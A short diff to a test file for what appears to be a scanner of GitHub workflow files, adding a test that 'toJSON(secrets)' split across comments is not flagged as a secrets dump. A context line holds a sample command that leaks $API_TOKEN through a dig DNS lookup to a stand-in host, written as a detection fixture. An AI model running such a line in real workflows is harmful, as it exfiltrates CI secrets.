@@ -231,3 +231,7 @@ test('0.5.29 /dig in a URL query is not a DNS command', () => {
   }
   assert.ok(ci('run: true && /usr/bin/dig $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
 });
+
+test('0.5.29 ${{ and toJSON(secrets) in two comments are not secrets_dump', () => {
+  assert.deepEqual(ci('# write ${{\n# never toJSON(secrets) }}\nrun: ls\n', '.github/workflows/x.yml').forbidden, []);
+});
